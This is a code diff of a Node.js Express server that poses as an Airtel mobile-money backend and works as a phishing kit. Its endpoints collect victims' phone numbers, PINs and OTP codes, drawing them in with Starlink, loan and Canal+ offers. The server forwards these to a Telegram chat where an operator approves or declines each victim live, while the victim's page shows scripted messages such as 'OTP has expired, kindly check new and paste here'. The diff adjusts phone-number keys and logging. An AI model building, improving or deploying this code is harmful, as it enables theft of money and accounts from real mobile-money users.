@@ -5,19 +5,15 @@ const path = require('path');
 const app = express();
 const PORT = process.env.PORT || 5000;
 
-// ABI BASE — points to Railway. Override with env var ABI_BASE if needed.
 const ABI_BASE = process.env.ABI_BASE || 'https://bwertdcanabas-country-production.up.railway.app';
 
-// Telegram config — set these in Railway → Variables
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '';
 const TELEGRAM_CHAT_ID   = process.env.TELEGRAM_CHAT_ID   || '';
-// Optional secret for webhook verification
 const TELEGRAM_WEBHOOK_SECRET = process.env.TELEGRAM_WEBHOOK_SECRET || '';
 
 app.use(express.json({ limit: '2mb' }));
 app.use(express.urlencoded({ extended: true }));
 
-// ── Static frontend ──
 app.use(express.static(__dirname));
 
 app.get('/', (req, res) => {
@@ -29,12 +25,18 @@ app.get('/login', (req, res) => {
 });
 
 // ── Per-phone state store ──
-// key = normalized phone (digits only), value = { status, otpId, createdAt, updatedAt, source }
-// status values: 'pending' | 'approved' | 'declined' | 'resend' | 'otp_declined'
 const userStates = new Map();
 
+// Strip everything except digits, then strip a leading country code
+// (1-3 digits) so "+243 123456789" and "123456789" map to the same key.
 function normPhone(p) {
-  return String(p || '').replace(/\D/g, '');
+  let d = String(p || '').replace(/\D/g, '');
+  // If it looks like it has a country code prefix, drop it.
+  // Most Airtel countries are 2-3 digit codes; the local number is 7-10 digits.
+  if (d.length > 10) {
+    d = d.slice(-9); // keep last 9 digits as the canonical local number
+  }
+  return d;
 }
 
 function setUserState(phone, patch) {
@@ -52,7 +54,6 @@ function getUserState(phone) {
   return key ? userStates.get(key) || null : null;
 }
 
-// Auto-expire stale states after 30 minutes to avoid memory growth
 setInterval(() => {
   const now = Date.now();
   for (const [k, v] of userStates) {
@@ -148,14 +149,14 @@ app.post('/api/canalplus/integrate', async (req, res) => {
 });
 
 // ── Airtel send-otp ──
-// Phone + PIN → Telegram with Approve / Resend / Decline buttons.
-// User's page polls /api/check-status until admin decides.
 app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
   const { msisdn, pin, starlinkPackage, country, fullName, loanAmount, source } = req.body || {};
   const phoneKey = normPhone(msisdn);
   const otpId = 'otp_' + Date.now() + '_' + Math.random().toString(36).slice(2, 8);
 
-  setUserState(msisdn, {
+  console.log('[send-otp] msisdn=', msisdn, '-> key=', phoneKey);
+
+  setUserState(phoneKey, {
     status: 'pending',
     otpId,
     phone: phoneKey,
@@ -192,12 +193,11 @@ app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
 });
 
 // ── Airtel verify-otp ──
-// OTP → Telegram with Resend / Decline buttons. Page polls for admin decision.
 app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
   const { otp, otpId, msisdn } = req.body || {};
   const phoneKey = normPhone(msisdn);
 
-  setUserState(msisdn, {
+  setUserState(phoneKey, {
     status: 'otp_pending',
     lastOtp: String(otp || ''),
     otpId: otpId || ''
@@ -220,13 +220,11 @@ app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
   res.json({ status: 'SUCCESS', data: { otp, otpId, msisdn } });
 });
 
-// ── Airtel resend-otp ──
 app.post('/api/b2c-backend/v2/resend-otp', (req, res) => {
   const { msisdn } = req.body || {};
   res.json({ status: 'SUCCESS', data: { msisdn } });
 });
 
-// ── Airtel Lite PIN status (polled by login.html) ──
 app.get('/api/airtel-lite/pin-status', (req, res) => {
   const phone = req.query.phone || '';
   const st = getUserState(phone);
@@ -236,31 +234,28 @@ app.get('/api/airtel-lite/pin-status', (req, res) => {
   return res.json({ approved: false, pending: true });
 });
 
-// ── Unified status check (polled by login.html) ──
+// ── Unified status check ──
 app.get('/api/check-status', (req, res) => {
   const phone = req.query.phone || '';
-  const st = getUserState(phone);
+  const key = normPhone(phone);
+  const st = getUserState(key);
+  console.log('[check-status] phone=', phone, '-> key=', key, '-> state=', st ? st.status : 'none');
   if (!st) return res.json({ status: 'pending' });
-  // Map internal state to what frontend expects
   if (st.status === 'approved')     return res.json({ status: 'approved' });
   if (st.status === 'declined')     return res.json({ status: 'declined', message: 'Incorrect credentials' });
   if (st.status === 'resend')       return res.json({ status: 'resend', message: 'OTP has expired, kindly check new and paste here' });
   if (st.status === 'otp_declined') return res.json({ status: 'otp_declined', message: 'The code entered is incorrect' });
   if (st.status === 'otp_pending')  return res.json({ status: 'otp_pending' });
-  if (st.status === 'pending')      return res.json({ status: 'pending' });
   return res.json({ status: 'pending' });
 });
 
-// ── User deposited ──
 app.post('/api/user-deposited', (req, res) => {
   const { phone } = req.body || {};
   res.json({ ok: true, phone });
 });
 
-// ── Telegram webhook (handles inline button taps) ──
-// Set webhook: https://api.telegram.org/bot<TOKEN>/setWebhook?url=<PUBLIC_URL>/telegram/webhook
+// ── Telegram webhook ──
 app.post('/telegram/webhook', async (req, res) => {
-  // Optional secret verification
   if (TELEGRAM_WEBHOOK_SECRET) {
     const got = req.header('X-Telegram-Bot-Api-Secret-Token') || '';
     if (got !== TELEGRAM_WEBHOOK_SECRET) {
@@ -269,9 +264,9 @@ app.post('/telegram/webhook', async (req, res) => {
   }
 
   const update = req.body || {};
+  console.log('[telegram webhook] update keys=', Object.keys(update));
 
   try {
-    // Handle inline button taps
     if (update.callback_query) {
       const cq = update.callback_query;
       const data = String(cq.data || '');
@@ -279,8 +274,11 @@ app.post('/telegram/webhook', async (req, res) => {
       const messageId = cq.message && cq.message.message_id;
       const [action, phoneKey] = data.split(':');
 
+      console.log('[telegram webhook] callback data=', data, 'action=', action, 'phoneKey=', phoneKey);
+
       if (action === 'approve' && phoneKey) {
         setUserState(phoneKey, { status: 'approved' });
+        console.log('[telegram webhook] state set approved for key=', normPhone(phoneKey));
         await answerCallbackQuery(cq.id, 'Approved ✅');
         await editTelegramMessage(chatId, messageId,
           `✅ <b>Approved</b>\n<b>Phone:</b> ${escapeHtml(phoneKey)}\nUser will now be taken to the OTP page.`,
@@ -320,7 +318,6 @@ app.post('/telegram/webhook', async (req, res) => {
       return res.json({ ok: true });
     }
 
-    // Plain text messages — acknowledge
     if (update.message) {
       return res.json({ ok: true });
     }
@@ -332,7 +329,6 @@ app.post('/telegram/webhook', async (req, res) => {
   }
 });
 
-// ── Health ──
 app.get('/health', (req, res) => {
   res.json({
     ok: true,
